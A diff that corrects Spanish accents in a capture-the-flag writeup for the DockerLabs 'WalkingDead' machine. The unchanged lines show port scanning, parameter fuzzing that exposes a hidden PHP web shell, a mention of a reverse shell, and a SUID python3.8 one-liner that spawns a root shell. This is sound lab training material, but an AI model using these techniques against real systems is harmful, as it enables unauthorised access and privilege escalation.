@@ -3,23 +3,23 @@ title: "WalkingDead"
 description: "Una ruta oculta en el código fuente da ejecución remota de comandos; escalada mediante SUID."
 date: 2026-10-01 12:00:00 +0100
 categories: [Writeups, DockerLabs]
-tags: [dockerlabs, facil, fuzzing, rce, suid]
+tags: [dockerlabs, fácil, fuzzing, rce, suid]
 image:
   path: /assets/img/portadas/walkingdead.png
   alt: "Portada del writeup de WalkingDead"
 render_with_liquid: false
 ---
 
-## Enumeracion
+## Enumeración
 
-Empiezo haciendo un ping a la maquina para saber con los TTLs que sistema operativo es.
+Empiezo haciendo un ping a la máquina para saber con los TTLs que sistema operativo es.
 
 `ping -c 1 172.17.0.2`
 `64 bytes from 172.17.0.2: icmp_seq=1 ttl=64 time=0.378 ms`
 
 Con esto podemos saber que es linux.
 
-Sigo enumerando con nmap para ver que puertos tiene abiertos.
+Sigo enumerando con nmap para ver qué puertos tiene abiertos.
 
 `nmap -sVC -p- --min-rate 5000 172.17.0.2 -oG escaneo`
 
@@ -36,7 +36,7 @@ MAC Address: D2:B0:06:19:01:23 (Unknown)
 Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
 ```
 
-Puertos encontrados tras la enumeracion.
+Puertos encontrados tras la enumeración.
 
 ```
 SSH/22
@@ -47,9 +47,9 @@ Apache/80
 Ya que por ahora no tengo credenciales descarto el ssh y empiezo a analizar el apache.
 
 
-## Analisis puerto 80
+## Análisis puerto 80
 
-Empiezo haciendo un curl para ver que contiene la pagina a detalle.
+Empiezo haciendo un curl para ver qué contiene la página a detalle.
 
 `curl 172.17.0.2`
 
@@ -58,14 +58,14 @@ Empiezo haciendo un curl para ver que contiene la pagina a detalle.
 ```
 
 
-Aqui vemos algo interesante, pone que hay un panel de acceso en `/hidden/.shell.php` pero al entrar sale una pagina en blanco asi que decido fuzzear los parametros para a ver si encuentro algo.
+Aquí vemos algo interesante, pone que hay un panel de acceso en `/hidden/.shell.php` pero al entrar sale una página en blanco así que decido fuzzear los parámetros para a ver si encuentro algo.
 
 ### Fuzzeo
 
 `ffuf -u http://172.17.0.2/hidden/.shell.php?FUZZ=whoami -w /usr/share/wordlists/seclists/Discovery/Web-Content/burp-parameter-names.txt`
 ```cmd                     [Status: 200, Size: 9, Words: 1, Lines: 2, Duration: 7ms]```
 
-Una vez fuzzeado veo que el parametro cmd tiene un tamaño mayor a los demas, y al probarlo veo que hay RCE. Asi que ahora intento meter una revshell para conseguir acceso
+Una vez fuzzeado veo que el parámetro cmd tiene un tamaño mayor a los demás, y al probarlo veo que hay RCE. Así que ahora intento meter una revshell para conseguir acceso
 
 
 ### Primer acceso
@@ -126,9 +126,9 @@ Sigo con los binarios SUID.
 ```
 
 
-Aqui veo algo interesante en los binarios SUID hay uno llamado  `/usr/bin/python3.8`
+Aquí veo algo interesante en los binarios SUID hay uno llamado  `/usr/bin/python3.8`
 
-Una vez visto esto voy a escalar privilegios usando este SUID usando la libreria os.
+Una vez visto esto voy a escalar privilegios usando este SUID usando la librería os.
 
 ```
 /usr/bin/python3.8 -c 'import os; os.setuid(0); os.setgid(0); os.system("/bin/sh")'
@@ -137,7 +137,7 @@ root
 ```
 
 
-### Explicacion SUID
+### Explicación SUID
 
 Lo que hacemos `os.setuid(0)` es fijar el UID del proceso a `0` que es el UID de root. Y con `os.setgid(0)` hacemos lo mismo pero para el grupo y con `os.system("/bin/sh")` lanzamos la shell.
 
